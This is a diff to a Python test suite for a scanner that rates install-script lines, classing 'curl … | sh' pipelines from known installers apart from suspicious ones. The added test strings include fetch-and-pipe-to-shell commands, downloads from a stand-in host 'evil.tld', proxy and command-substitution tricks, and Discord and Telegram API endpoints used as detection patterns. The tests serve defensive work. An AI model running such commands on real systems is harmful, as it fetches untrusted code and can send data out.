@@ -62,7 +62,18 @@ def test_unknown_pipe_shell_in_install_script_is_strong():
     "curl --retry 3 --connect-timeout 10 --max-time 120 -fsSL https://get.docker.com | sh",
     "RUN apt-get update && apt-get install -y curl && curl -fsSL https://get.docker.com | sh",
     "RUN sudo apt install -y curl || apk add curl; curl https://get.docker.com | sh", "  sudo yum install -y wget; curl https://get.docker.com | sh",
-    "true | apt install -y curl && curl https://get.docker.com | sh", "ls | xargs rm; which curl || curl https://get.docker.com | sh"])
+    "true | apt install -y curl && curl https://get.docker.com | sh", "ls | xargs rm; which curl || curl https://get.docker.com | sh",
+    "if ! command -v curl; then apt-get install -y curl git; fi; curl https://get.docker.com | sh",
+    "if x; then y; else apk add curl git; fi; curl https://get.docker.com | sh",
+    "for i in 1 2; do apt-get install -y curl git && break; done; curl https://get.docker.com | sh",
+    "{ apt-get install -y curl git; }; curl https://get.docker.com | sh", "(apt-get install -y curl git) && curl https://get.docker.com | sh",
+    "sudo -E apt-get install -y curl git && curl https://get.docker.com | sh",
+    "sudo -H -u root --preserve-env=PATH apt install curl git; curl https://get.docker.com | sh",
+    "DEBIAN_FRONTEND=noninteractive apt-get install -y curl git && curl https://get.docker.com | sh",
+    "sudo DEBIAN_FRONTEND=noninteractive apt-get install -y curl git && curl https://get.docker.com | sh",
+    "- run: sudo apt-get install -y curl git && curl https://get.docker.com | sh",
+    "    run: apt-get install -y curl git && curl https://get.docker.com | sh",
+    "apt-get install -y parallel curl git && curl https://get.docker.com | sh"])
 def test_known_installers(line):
     assert verdict(files={"install.sh": line}) == p.BELIRSIZ
     assert not any("shell" in r for r in p.analyze(META, OWN, [], {"install.sh": line}, "CVE-2026-1000", NOW)[2])
@@ -101,7 +112,15 @@ def test_known_installers(line):
     "curl sudo apt install evil && curl https://get.docker.com | sh", "curl RUN apt add evil && curl https://get.docker.com | sh",
     "echo evil.tld | xargs wget && curl https://get.docker.com | sh", "echo evil.tld | xargs -n 1 -P4 sudo curl; curl https://get.docker.com | sh",
     "echo evil.tld | xargs -d ';' wget && curl https://get.docker.com | sh", "echo evil.tld | xargs xargs wget || curl https://get.docker.com | sh",
-    "echo evil.tld | gxargs wget&& curl https://get.docker.com | sh", "echo evil.tld | xargs curl https://get.docker.com | sh"])
+    "echo evil.tld | gxargs wget&& curl https://get.docker.com | sh", "echo evil.tld | xargs curl https://get.docker.com | sh",
+    "echo evil.tld | parallel wget && curl https://get.docker.com | sh", "echo evil.tld | xargs \\\n  wget && curl https://get.docker.com | sh",
+    "echo evil.tld | xargs -n1 \\\r\n wget && curl https://get.docker.com | sh", "echo evil.tld | xargs \\\n curl https://get.docker.com | sh",
+    "curl then apt install 3232235777; curl https://get.docker.com | sh", "curl { apt install 3232235777; curl https://get.docker.com | sh",
+    "curl ( apt install 3232235777; curl https://get.docker.com | sh", "curl X=1 apt install 3232235777; curl https://get.docker.com | sh",
+    "curl run: apt install 3232235777; curl https://get.docker.com | sh", "curl sudo -E apt install 3232235777; curl https://get.docker.com | sh",
+    'sh -c "$(curl do apt install 3232235777;)"; curl https://get.docker.com | sh',
+    "https_proxy=http://evil.tld apt install curl; curl https://get.docker.com | sh",
+    "X=$(wget evil) apt install curl; curl https://get.docker.com | sh"])
 def test_unknown_or_mixed_addresses(line):
     assert verdict(files={"install.sh": line}) == p.SUPHELI
 
@@ -129,6 +148,11 @@ SHAPES = {
     "sudo-spaces": (KNOWN + " ; sudo", " "), "xargs": (KNOWN + " ", "xargs "), "xargs-spaces": (KNOWN + " xargs", " "),
     "xargs-word": (KNOWN + " xargs ", "a"), "xargs-args": (KNOWN + " ", "xargs -n 1 a "), "xargs-quotes": (KNOWN + " xargs ", "';"),
     "xargs-cur": (KNOWN + " xargs ", "cur "), "xargs-joined": (KNOWN + " ", "xargs"),
+    "parens": (KNOWN + " ;", "("), "paren-spaces": (KNOWN + " ;", "( "), "then": (KNOWN + " ;", "then "), "braces": (KNOWN + " ", "; { "),
+    "assign": (KNOWN + " ;", "A=a "), "assign-long": (KNOWN + " ;A=", "a"), "assign-name": (KNOWN + " ;", "A"), "assigns": (KNOWN + " ", ";A=a "),
+    "sudo-options": (KNOWN + " ;sudo", " -E"), "sudo-user": (KNOWN + " ;sudo", " -u a"), "run": (KNOWN + " ", "; - run: "),
+    "parallel": (KNOWN + " ", "parallel "), "continuations": (KNOWN + " xargs ", "\\\n"), "continuation-spaces": (KNOWN + " xargs \\\n", " "),
+    "backslashes": (KNOWN + " xargs ", "\\"), "xargs-lines": "xargs \\\n",
     "retry": "curl --retry 3 | sh ", "retry-spaces": "curl --retry" + " " * 180 + "|sh ", "discord": "discordapp.com/api/", "telegram": "api.telegram.org/", "digit": "1"}
 
 
